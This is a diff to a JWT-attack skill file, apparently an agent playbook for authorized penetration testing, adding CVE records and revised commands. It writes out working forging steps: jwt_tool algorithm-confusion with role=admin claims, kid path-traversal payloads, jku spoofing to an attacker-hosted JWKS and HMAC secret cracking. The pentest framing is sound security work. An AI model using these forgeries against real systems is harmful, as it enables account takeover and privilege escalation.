@@ -1,8 +1,8 @@
 ---
 name: godmode-jwt
 description: "JSON Web Token attacks for authorized web/API/mobile testing: forge and tamper with JWTs via alg:none, RS256->HS256 algorithm confusion (public key as HMAC secret), weak HMAC-secret cracking (hashcat/jwt_tool), kid header injection (path traversal, SQLi, command), jku/x5u header SSRF to attacker JWKS, JWKS spoofing, claim tampering (sub/role/admin), expiry and replay, and ES256 psychic-signature (CVE-2022-21449) issues. Covers token discovery, header/claim decoding, key sourcing, jwt_tool automation and Burp JWT Editor. Load when a session, bearer, access, id, or refresh token is a JWT (eyJ...), or when triaging a suspected JWT auth flaw."
-version: "1.1.0"
-last_verified: "2026-12-25"
+version: "1.2.0"
+last_verified: "2026-12-31"
 category: auth
 surface: "Web / API / mobile token-based authentication"
 severity: critical
@@ -34,7 +34,9 @@ cwe:
   - CWE-287
 owasp:
   - "A07:2021"
+  - "A07:2025"
   - "A02:2021"
+  - "A04:2025"
   - "WSTG-SESS-10"
 capec:
   - CAPEC-473
@@ -85,6 +87,16 @@ sources:
   - title: "INCIBE-CERT — CVE-2026-44699 (LibJWT zero-length HMAC key via alg-less JWK)"
     url: "https://www.incibe.es/en/incibe-cert/early-warning/vulnerabilities/cve-2026-44699"
     date: "2026"
+    kind: cve
+  - title: "PortSwigger Web Security Academy — Algorithm confusion attacks (deriving public keys with sig2n)"
+    url: "https://portswigger.net/web-security/jwt/algorithm-confusion"
+    kind: docs
+  - title: "silentsignal/rsa_sign2n — RSA public key recovery from two signatures"
+    url: "https://github.com/silentsignal/rsa_sign2n"
+    kind: tool
+  - title: "NVD — CVE-2026-22817 (Hono JWK/JWKS middleware algorithm confusion)"
+    url: "https://nvd.nist.gov/vuln/detail/CVE-2026-22817"
+    date: "2026-01-13"
     kind: cve
   - title: "Tenable WAS — JWT signature bypass via kid SQL injection (plugin 115299)"
     url: "https://www.tenable.com/plugins/was/115299"
@@ -171,7 +183,7 @@ Probe 1 accepted (tamper + keep sig)         -> verification off. Forge freely. 
 else Probe 2 accepted (alg:none family)      -> forge with no key. STOP.
 else alg == HS*                              -> crack secret OFFLINE (Section 3). zero target noise.
 else alg == RS*/ES* AND public key obtainable-> algorithm confusion RS->HS (Section 2).
-     | no JWKS exposed                        -> recover public key from 2 tokens (rsa_sign2n).
+     | no JWKS exposed                        -> derive public key from 2 tokens (sig2n / rsa_sign2n).
 else kid present                             -> kid injection: /dev/null empty-key > SQLi > path (Section 4).
 else jku/x5u honored                         -> host attacker JWKS, SSRF the fetch (Section 5).
 else jwk/x5c honored                         -> embed self-signed key (Section 6).
@@ -207,14 +219,16 @@ The server verifies RS256 with an RSA **public** key. If it can be tricked into 
 ```bash
 # 1. Obtain the public key.
 #    - JWKS endpoint: GET /.well-known/jwks.json  (n,e -> construct PEM)
-#    - TLS cert / docs, or recover it from two tokens (jwt_tool/rsa_sign2n)
+#    - docs / mobile app bundle, or derive it from two RS* tokens with PortSwigger's sig2n
+#      (wrapper of silentsignal/rsa_sign2n; jwt_tool has no two-token recovery):
+docker run --rm -it portswigger/sig2n "$JWT1" "$JWT2"   # candidate keys + one test token each
 # 2. jwt_tool algorithm-confusion mode:
 python3 jwt_tool.py "$JWT" -X k -pk public.pem   # 'k' = key confusion, sign HS256 with public.pem
-# 3. Tamper claims first, then sign:
-python3 jwt_tool.py "$JWT" -T -S hs256 -k public.pem
+# 3. Same, with a tampered claim:
+python3 jwt_tool.py "$JWT" -X k -pk public.pem -I -pc role -pv admin
 ```
 
-Burp **JWT Editor**: load the RSA public key as a *symmetric* HMAC key (Base64-encode the exact PEM bytes), change `alg` to HS256, edit claims, "Sign" with that key. The exact byte representation of the public key matters — a trailing newline or PEM vs DER mismatch breaks the HMAC. If you only have `n`/`e` from JWKS, derive the PEM; `rsa_sign2n` can also recover the public key from two valid tokens when no JWKS is exposed.
+Burp **JWT Editor**: load the RSA public key as a *symmetric* HMAC key (Base64-encode the exact PEM bytes), change `alg` to HS256, edit claims, "Sign" with that key. The exact byte representation of the public key matters — a trailing newline or PEM vs DER mismatch breaks the HMAC. If you only have `n`/`e` from JWKS, derive the PEM; PortSwigger's `sig2n` (from `rsa_sign2n`) derives candidate public keys from two valid RS* tokens when no JWKS is exposed; the candidate whose test token the server accepts is the real key.
 
 ### 3. Weak HMAC secret cracking (HS256/384/512)
 
@@ -241,7 +255,7 @@ Once cracked, sign a forged token with the recovered secret (`jwt_tool ... -S hs
 ```text
 # Path traversal to a predictable-content file -> sign with that file's bytes as the HMAC secret.
 # A classic: point kid at an empty / all-zero / predictable file.
-{"alg":"HS256","kid":"../../../../../../dev/null"}      # key = "" -> sign HS256 with empty secret
+{"alg":"HS256","kid":"../../../../../../dev/null"}      # key = "" -> sign with an empty secret (or a single null byte, AA== in JWT Editor, if the lib rejects empty keys)
 {"alg":"HS256","kid":"/dev/null"}
 {"alg":"HS256","kid":"../../../../etc/hostname"}        # if content is readable/guessable
 
@@ -274,7 +288,7 @@ jku=https://trusted.example.com.attacker.oast/jwks.json       # suffix match fla
 # Or chain an open redirect / SSRF on the trusted host to reach your JWKS.
 ```
 
-jwt_tool: `-X s` (jku spoof) and `-X i` (jwk header injection) automate the token side; you still host the JWKS.
+jwt_tool: `-X s -ju <your-jwks-url>` (jku spoof; it writes the JWKS you then host) and `-X i` (jwk header injection) automate the token side; you still host the JWKS.
 
 ### 6. `jwk` / `x5c` self-signed key injection
 
@@ -287,11 +301,16 @@ python3 jwt_tool.py "$JWT" -X i        # inject a self-generated jwk into the he
 ### 7. Algorithm-specific crypto bugs
 
 - **ES256/384/512 "psychic signatures" (CVE-2022-21449):** vulnerable Java (15–18) accepted an ECDSA signature of `(r=0, s=0)`, i.e. a blank/zero signature, as valid. If the target verifies ECDSA JWTs on a vulnerable JVM, a zeroed signature forges any token. Test with a zero `r`/`s` signature.
-- **Null / empty signature on asymmetric algs:** independent of the above, try an empty third segment against RS/ES verifiers — broken libraries have skipped the check.
+- **Null / empty signature on asymmetric algs:** independent of the above, try an empty third segment against RS/ES verifiers — broken libraries have skipped the check. jwt_tool: `-X p` (psychic), `-X n` (null signature), `-X b` (blank HMAC password).
+- **Tervoort, "Three New Attacks Against JSON Web Tokens" (Black Hat USA 2023):**
+  1. *Sign/encrypt confusion* — a library that also accepts JWE decrypts a token you encrypted to the server's RSA **public** key and treats it as authentic (Authlib < 1.1.0, JWCrypto < 1.4, jwx < 0.12.0 per the paper). Test: when the token is RS*-signed, send a compact JWE (5 segments, `alg` RSA-OAEP) carrying your claims.
+  2. *Polyglot token* — python-jwt < 3.3.4 (CVE-2022-39227) parsed the compact form itself but let jwcrypto verify the JSON serialization, so the verified payload and the payload used differ.
+  3. *"Billion hashes" DoS* — JWE `PBES2-*` with a huge `p2c` iteration count makes PBKDF2 run before the tag check fails (npm `jose`, CVE-2022-36083; jose-jwt < 4.1). Prove with a modest `p2c` and a timing delta only.
+  Payload shapes: [`arsenal.md`](arsenal.md) section 9.
 
 ### Claim tampering & replay
 
-Once you control the signature, change what matters: `role`/`is_admin`/`scope`/`groups` for privilege escalation; `sub`/`user_id`/`email` for identity swap (IDOR-on-steroids). For replay, check whether `exp` is enforced (send an expired token) and whether tokens are single-use or `jti` is tracked.
+Once you control the signature, change what matters: `role`/`is_admin`/`scope`/`groups` for privilege escalation; `sub`/`user_id`/`email` for identity swap (cross-account access). For replay, check whether `exp` is enforced (send an expired token) and whether tokens are single-use or `jti` is tracked.
 
 ---
 
@@ -336,11 +355,11 @@ Verify every CVE number and affected version against the vendor advisory before 
 
 | Date | Technique / CVE | Applies to | Notes / Source |
 |---|---|---|---|
-| 2026 | **CVE-2026-44699 (LibJWT)** — a JWK with no `alg` lets the verifier pick the algorithm from the token header; HMAC then runs with a **zero-length key**, so forging needs no secret | apps using vulnerable LibJWT | INCIBE-CERT — verify version range; a modern "empty-key" confusion |
-| 2026 | **Algorithm-confusion CVEs keep landing** — e.g. Hono JWT middleware and Parse Server OAuth adapters (reported CVSS ~9.3) | framework JWT middleware / SSO adapters | verify exact CVE IDs + affected versions against the vendor advisory before citing |
-| 2025 | **python-jose `alg:none` acceptance** (reported CVE-2025-61152) | apps using affected python-jose | verify against advisory; classic none-acceptance regression |
+| 2026-05 | **CVE-2026-44699 (LibJWT)** — an RSA JWK with no `alg` is accepted as the key for an HS256/384/512 token; on the OpenSSL backend HMAC then runs with a **zero-length key**, so forging needs no secret | libjwt 3.0.0 to 3.3.2 (fixed 3.3.3) | cvelistV5 / INCIBE-CERT |
+| 2026-01 | **CVE-2026-22817 / CVE-2026-22818 (Hono)** — JWK/JWKS JWT middleware let the token header's `alg` drive verification when the selected JWK had no `alg`: algorithm confusion, forged tokens in some configs; fixed 4.11.4 | Hono < 4.11.4 | cvelistV5 records (GitHub CNA) |
+| 2025-10 | **CVE-2025-61152 (python-jose `alg:none`)** — **disputed**: the record notes all parties agree it only occurs with `verify_signature: False` | apps that disable verification | do not cite as a library bug; the real finding is the app's verify-off config |
 | 2022-04 | **CVE-2022-21449 "Psychic Signatures"** — ECDSA `(0,0)` accepted as valid | Java 15–18 verifying ES256/384/512 JWTs | Blank signature forges any ES* token — NVD |
-| 2023-08 | **Three New Attacks on JWT** — polyglot tokens, `jku`/JWKS confusion, sign/encrypt mix-ups in JOSE libs | JOSE/JWE-capable stacks | Tervoort, Black Hat USA 2023 whitepaper |
+| 2023-08 | **Three New Attacks on JWT** — sign/encrypt confusion (JWE to the public key), polyglot JWS (CVE-2022-39227), PBES2 `p2c` "billion hashes" DoS (CVE-2022-36083) | JOSE libs that accept JWE/JSON serialization/PBES2 by default | Tervoort (Secura), Black Hat USA 2023 whitepaper |
 | 2024 | **CVE-2024-54150 (cjwt)** — algorithm-confusion token forgery, fixed 2.3.0 | apps embedding cjwt | PentesterLab write-up; verify version range |
 | ongoing | **`kid` SQL injection -> signature bypass** — kid value reaches a key-lookup query; UNION a known key, sign with it | apps using `kid` as a DB key selector | Tenable WAS plugin 115299 documents the pattern |
 | ongoing | **Mixed-case `none`** (`None`/`NONE`/`nOnE`) past naive filters | libs blocking only lowercase | RFC 8725 explicitly warns |
@@ -383,7 +402,7 @@ python3 jwt_tool.py "$JWT" -X a          # alg:none
 python3 jwt_tool.py "$JWT" -C -d wordlist.txt            # HS* weak secret
 hashcat -m 16500 jwt.txt rockyou.txt
 python3 jwt_tool.py "$JWT" -X k -pk public.pem           # RS256->HS256 confusion
-python3 jwt_tool.py "$JWT" -X s                          # jku spoof (+ host your JWKS)
+python3 jwt_tool.py "$JWT" -X s -ju https://oast/jwks.json  # jku spoof; host the JWKS it writes
 python3 jwt_tool.py "$JWT" -X i                          # jwk header injection
 #    kid: {"kid":"../../../../dev/null"} -> sign HS256 with empty secret
 # 4. forge privileged token for YOUR test account, do one safe read, screenshot
@@ -400,11 +419,14 @@ python3 jwt_tool.py "$JWT" -X i                          # jwk header injection
 
 ## Key References
 
-- CWE-347 (improper signature verification), CWE-345, CWE-287; OWASP A07:2021, A02:2021, WSTG-SESS-10; CAPEC-473; ATT&CK T1550.001, T1606.001.
+- CWE-347 (improper signature verification), CWE-345, CWE-287; OWASP A07:2021/A07:2025, A02:2021/A04:2025, WSTG-SESS-10; CAPEC-473; ATT&CK T1550.001, T1606.001.
 - PortSwigger Web Security Academy — JWT attacks — https://portswigger.net/web-security/jwt
 - jwt_tool (ticarpi) — https://github.com/ticarpi/jwt_tool
 - Tervoort, "Three New Attacks Against JSON Web Tokens," Black Hat USA 2023 — https://i.blackhat.com/BH-US-23/Presentations/US-23-Tervoort-Three-New-Attacks-Against-JSON-Web-Tokens-whitepaper.pdf
 - NVD — CVE-2022-21449 — https://nvd.nist.gov/vuln/detail/CVE-2022-21449
+- PortSwigger — Algorithm confusion: deriving public keys from existing tokens (sig2n) — https://portswigger.net/web-security/jwt/algorithm-confusion
+- silentsignal/rsa_sign2n — https://github.com/silentsignal/rsa_sign2n
+- CVE-2026-22817 / CVE-2026-22818 (Hono JWK alg confusion) — https://nvd.nist.gov/vuln/detail/CVE-2026-22817
 - PentesterLab — CVE-2024-54150 algorithm confusion — https://pentesterlab.com/blog/another-jwt-algorithm-confusion-cve-2024-54150
 - INCIBE-CERT — CVE-2026-44699 (LibJWT zero-length HMAC key) — https://www.incibe.es/en/incibe-cert/early-warning/vulnerabilities/cve-2026-44699
 - Tenable WAS — JWT signature bypass via kid SQLi (plugin 115299) — https://www.tenable.com/plugins/was/115299
